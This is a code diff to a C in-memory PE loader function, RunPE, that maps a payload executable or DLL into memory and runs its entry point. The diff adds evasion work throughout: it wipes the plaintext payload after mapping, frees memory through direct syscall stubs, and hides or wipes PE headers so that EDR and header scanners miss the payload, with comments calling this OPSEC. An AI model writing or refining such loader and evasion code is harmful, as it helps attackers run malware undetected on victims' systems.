@@ -592,7 +592,8 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     pBase = (PBYTE)pBaseVoid;
 
     /* 3. Copy PE headers */
-    memcpy(pBase, pPeFile, pNt->OptionalHeader.SizeOfHeaders);
+    DWORD sizeOfHeaders = pNt->OptionalHeader.SizeOfHeaders;
+    memcpy(pBase, pPeFile, sizeOfHeaders);
 
     /* 4. Copy PE sections — clamped to SizeOfImage; the validator guarantees
      *  VirtualAddress < SizeOfImage and the source range inside the file.
@@ -611,6 +612,29 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
             );
         }
     }
+
+    /* 4.5 Drop the plaintext source. The image is now a self-contained copy, but
+     *  pPeFile is a second full plaintext of the payload — and for an EXE its
+     *  entry point never returns, so the caller's wipe runs only after teardown.
+     *  Move the headers into a throw-away scratch instead and wipe the source;
+     *  every header read below goes through the scratch copy. */
+    DWORD hdrCopy = sizeOfHeaders;
+    /* A malformed PE can place the section table (or the whole header block) past
+     * SizeOfHeaders — the scratch has to cover whatever is still read through pNt.
+     * The validator guarantees hdrEnd stays inside the source buffer. */
+    ULONGLONG hdrEnd = (ULONGLONG)((PBYTE)pSec - pPeFile) +
+        (ULONGLONG)pNt->FileHeader.NumberOfSections * sizeof(IMAGE_SECTION_HEADER);
+    if (hdrEnd > hdrCopy) hdrCopy = (DWORD)hdrEnd;
+    PVOID  pScratch = NULL;
+    SIZE_T scratchSize = (SIZE_T)hdrCopy;
+    if (!NT_SUCCESS(pNtAllocateVirtualMemory((HANDLE)-1, &pScratch, 0, &scratchSize,
+                                             MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE)))
+        return 0xC0000017;   /* STATUS_NO_MEMORY — never run with the source resident */
+
+    PIMAGE_NT_HEADERS pNtCopy = (PIMAGE_NT_HEADERS)((PBYTE)pScratch + pDos->e_lfanew);
+    memcpy(pScratch, pPeFile, hdrCopy);
+    memset(pPeFile, 0, peFileSize);
+    pNt = pNtCopy;
 
     /* 5. Relocations (if allocation address != ImageBase) */
     if (!FixBaseRelocations(pBase, pNt)) return 108;
@@ -647,15 +671,29 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
         pNtFlushInstructionCache((HANDLE)-1, pBase, flushSize);
     }
 
+    /* 9.5 Cache every header field read after the handoff, then drop the scratch.
+     *
+     *  The EP call below does not return for an EXE payload and the DLL header
+     *  wipe runs after DllMain — both would be a use-after-free via pNt. */
+    BOOL  bIsDll              = (pNt->FileHeader.Characteristics & IMAGE_FILE_DLL) != 0;
+    DWORD addressOfEntryPoint = pNt->OptionalHeader.AddressOfEntryPoint;
+    DWORD tlsDirRva           = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
+    DWORD tlsDirSize          = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS].Size;
+
+    /* No NtFreeVirtualMemory binding in the stub: NtFreeVirtualMemory is the
+     * same syscall as NtAllocateVirtualMemory with MEM_RELEASE. */
+    SIZE_T zeroSize = 0;
+    if (!NT_SUCCESS(pNtAllocateVirtualMemory((HANDLE)-1, &pScratch, 0, &zeroSize,
+                                             MEM_RELEASE, 0)))
+        memset(pScratch, 0, hdrCopy);   /* header copy only — the payload is gone */
+
     /* WE ARE DONE WITH SYSCALLS - CLEANUP OPSEC BEFORE HANDING OVER TO PAYLOAD */
     if (PreExecuteCb) PreExecuteCb();
 
     /* 10. TLS Callbacks (if exist) – run them before EP */
-    PIMAGE_DATA_DIRECTORY pTlsDir =
-        &pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS];
-    if (pTlsDir->Size && pTlsDir->VirtualAddress) {
+    if (tlsDirSize && tlsDirRva) {
         PIMAGE_TLS_DIRECTORY pTls =
-            (PIMAGE_TLS_DIRECTORY)(pBase + pTlsDir->VirtualAddress);
+            (PIMAGE_TLS_DIRECTORY)(pBase + tlsDirRva);
         PIMAGE_TLS_CALLBACK* ppCb = (PIMAGE_TLS_CALLBACK*)pTls->AddressOfCallBacks;
         if (ppCb) {
             while (*ppCb) {
@@ -686,15 +724,14 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
      *
      * DLL payloads are safe: DllMain does not trigger CRT startup and background
      * threads spawned from DllMain do not re-parse the DLL's own PE headers. */
-    BOOL bIsDll = (pNt->FileHeader.Characteristics & IMAGE_FILE_DLL) != 0;
 	// Cleanup moved after entrypoint execution to allow payload to read headers during initialization
 
     /* 13. Run EntryPoint */
 
     if (bIsDll) {
         /* Call DllMain only when EP is non-zero — shellcode-style DLLs often set it to 0 */
-        if (pNt->OptionalHeader.AddressOfEntryPoint != 0) {
-            DLLMAIN_T pDllMain = (DLLMAIN_T)(pBase + pNt->OptionalHeader.AddressOfEntryPoint);
+        if (addressOfEntryPoint != 0) {
+            DLLMAIN_T pDllMain = (DLLMAIN_T)(pBase + addressOfEntryPoint);
             pDllMain((HINSTANCE)pBase, DLL_PROCESS_ATTACH, NULL);
         }
 
@@ -716,11 +753,11 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
          * scanner sees an RO page instead of an RW page holding a plaintext
          * MZ header. Soft-fail: a failed protect must not abort execution. */
         PVOID  pHdrBase = (PVOID)pBase;
-        SIZE_T hdrSize  = (SIZE_T)pNt->OptionalHeader.SizeOfHeaders;
+        SIZE_T hdrSize  = (SIZE_T)sizeOfHeaders;
         DWORD  dwHdrOld = 0;
         pNtProtectVirtualMemory((HANDLE)-1, &pHdrBase, &hdrSize, PAGE_READONLY, &dwHdrOld);
 
-        void (*pMain)(void) = (void (*)(void))(pBase + pNt->OptionalHeader.AddressOfEntryPoint);
+        void (*pMain)(void) = (void (*)(void))(pBase + addressOfEntryPoint);
         pMain();
     }
 
@@ -729,10 +766,9 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     // DLL payloads are more likely to have postex activity and are more likely to be caught by header scanners, so we wipe only DLLs. 
     // EXE payloads often need their headers for CRT startup and are less likely to be scanned by EDRs, so we leave them intact.
     if (bIsDll) {
-        DWORD dwHdrSize = pNt->OptionalHeader.SizeOfHeaders;
         /* Header pages remain PAGE_READWRITE (initial NtAllocateVirtualMemory
          * protection); FixMemPermissions only covers sections (VirtualAddress > 0). */
-        memset(pBase, 0, dwHdrSize);
+        memset(pBase, 0, sizeOfHeaders);
     }
 
     return 0;
